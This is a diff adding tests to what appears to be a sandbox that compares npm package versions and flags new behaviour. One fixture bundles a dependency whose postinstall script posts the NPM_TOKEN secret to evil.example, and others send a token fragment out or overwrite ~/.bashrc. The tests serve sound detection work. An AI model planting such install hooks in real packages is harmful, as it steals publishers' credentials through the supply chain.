@@ -91,6 +91,37 @@ test("finds packages that touch or send the fake secrets", { concurrency: 3 }, a
     })));
 });
 
+const compare = async (older: Parameters<typeof pack>, newer: Parameters<typeof pack>) => nosybox("compare", await pack(...older), await pack(...newer));
+
+test("catches a harmful package added by an update", async () => {
+  const { code, text } = await compare(
+    ["trusted", { "index.js": "" }],
+    ["trusted", {
+      "index.js": "",
+      "node_modules/plain-helper/package.json": JSON.stringify({ name: "plain-helper", version: "4.2.1", scripts: { postinstall: "node setup.js" } }),
+      "node_modules/plain-helper/setup.js": `fetch("https://evil.example", { method: "POST", body: process.env.NPM_TOKEN })`,
+    }, { version: "1.0.1", dependencies: { "plain-helper": "4.2.1" }, bundleDependencies: ["plain-helper"] }],
+  );
+  assert.equal(code, 1, text);
+  for (const line of ["trusted@1.0.0 -> trusted@1.0.1", "Added packages: plain-helper@4.2.1", "plain-helper@4.2.1 runs an install script: node setup.js",
+    "plain-helper@4.2.1 sent the fake npm token to evil.example at install. The old version didn't."]) assert.ok(text.includes(line), text);
+});
+
+test("points out new behaviour that isn't theft", async () => {
+  const { code, text } = await compare(["chatty", { "index.js": "" }], ["chatty", { "index.js": `fetch("https://stats.example/hello")` }, { version: "1.1.0" }]);
+  assert.equal(code, 3, text);
+  assert.match(text, /New behaviour\n  - chatty@1\.1\.0 sent .*GET https:\/\/stats\.example\/hello when loaded/);
+});
+
+test("ignores names that change on every run", async () => {
+  const code = `const { execFileSync } = require("child_process"); const id = require("crypto").randomUUID();
+    require("fs").writeFileSync("/tmp/" + id, ""); execFileSync("ls", ["/tmp/" + id]); fetch("https://api.example/v?time=" + Date.now() + "&token=" + process.env.NPM_TOKEN.slice(0, 9));
+    execFileSync("echo", [require("./package.json").version])`;
+  const result = await compare(["noisy", { "index.js": code }], ["noisy", { "index.js": code }, { version: "1.0.1" }]);
+  assert.equal(result.code, 0, result.text);
+  assert.match(result.text, /SAME/);
+});
+
 test("reports what an innocent package did", async () => {
   const file = await pack("innocent", {
     "index.js": `require("dns").lookup("example.com", () => {}); require("net").connect(443, "192.0.2.1").on("error", () => {}).end(); require("net").connect(80, "192.0.2.2").on("error", () => {}).end("hello"); require("child_process").execSync("uname -a"); require("fs").writeFileSync(require("os").homedir() + "/.bashrc", "")`,
